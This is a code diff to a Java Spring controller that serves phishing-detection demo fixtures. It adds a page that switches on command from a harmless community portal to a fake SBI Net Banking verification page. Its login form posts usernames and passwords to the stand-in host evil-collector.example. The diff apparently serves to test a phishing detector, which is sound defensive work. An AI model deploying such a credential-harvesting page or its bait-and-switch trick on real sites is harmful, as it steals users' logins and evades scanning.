@@ -1,10 +1,10 @@
 package com.phishguard.controller;
 
+import java.util.Map;
+import java.util.concurrent.atomic.AtomicInteger;
 import org.springframework.context.annotation.Profile;
 import org.springframework.http.MediaType;
-import org.springframework.web.bind.annotation.GetMapping;
-import org.springframework.web.bind.annotation.RequestMapping;
-import org.springframework.web.bind.annotation.RestController;
+import org.springframework.web.bind.annotation.*;
 
 /**
  * Local phishing & benign demo fixtures, active ONLY when the "demo" Spring profile is enabled.
@@ -13,6 +13,8 @@ import org.springframework.web.bind.annotation.RestController;
 @RestController
 @RequestMapping("/demo")
 public class DemoFixtureController {
+
+    private final AtomicInteger mutatingSiteVersion = new AtomicInteger(1);
 
     @GetMapping(value = "/phish-sbi", produces = MediaType.TEXT_HTML_VALUE)
     public String phishSbi() {
@@ -87,6 +89,53 @@ public class DemoFixtureController {
               <h1>Financial Daily News</h1>
               <p>State Bank of India (SBI) reported steady quarterly deposit growth in its latest financial filing.</p>
               <p>Analysts noted stable net interest margins across public-sector banks.</p>
+            </body>
+            </html>
+            """;
+    }
+
+    @PostMapping("/mutating-site/state")
+    public Map<String, Object> setMutatingSiteVersion(@RequestParam(defaultValue = "2") int version) {
+        int clamped = (version <= 1) ? 1 : 2;
+        mutatingSiteVersion.set(clamped);
+        return Map.of("mutatingSiteVersion", clamped);
+    }
+
+    @GetMapping("/mutating-site/state")
+    public Map<String, Object> getMutatingSiteVersion() {
+        return Map.of("mutatingSiteVersion", mutatingSiteVersion.get());
+    }
+
+    @GetMapping(value = "/mutating-site", produces = MediaType.TEXT_HTML_VALUE)
+    public String mutatingSite() {
+        if (mutatingSiteVersion.get() <= 1) {
+            return """
+                <!DOCTYPE html>
+                <html lang="en">
+                <head><meta charset="UTF-8"><title>Horizon Portal - Community Updates</title></head>
+                <body style="margin:0;padding:28px;font-family:sans-serif;background:#f8fafc;color:#0f172a;">
+                  <h1>Horizon Community Portal</h1>
+                  <p>Welcome to our public information page. Read our latest community announcements and schedules.</p>
+                  <p>No login or sensitive information is required to browse public articles.</p>
+                </body>
+                </html>
+                """;
+        }
+        return """
+            <!DOCTYPE html>
+            <html lang="en">
+            <head><meta charset="UTF-8"><title>Horizon Portal - Urgent Account Verification</title></head>
+            <body style="margin:0;padding:28px;font-family:sans-serif;background:#fff1f2;color:#0f172a;">
+              <div style="background:#dc2626;color:#fff;padding:12px;border-radius:6px;margin-bottom:16px;">
+                <strong>SBI Net Banking — Urgent Security Verification Required</strong>
+              </div>
+              <h1>Horizon Community Portal</h1>
+              <p>Your account requires immediate verification. Enter your credentials below to restore access.</p>
+              <form action="http://evil-collector.example/collect" method="post" style="margin-top:16px;">
+                <input type="text" name="username" placeholder="Username" />
+                <input type="password" name="password" placeholder="Password" />
+                <button type="submit">Verify Now</button>
+              </form>
             </body>
             </html>
             """;
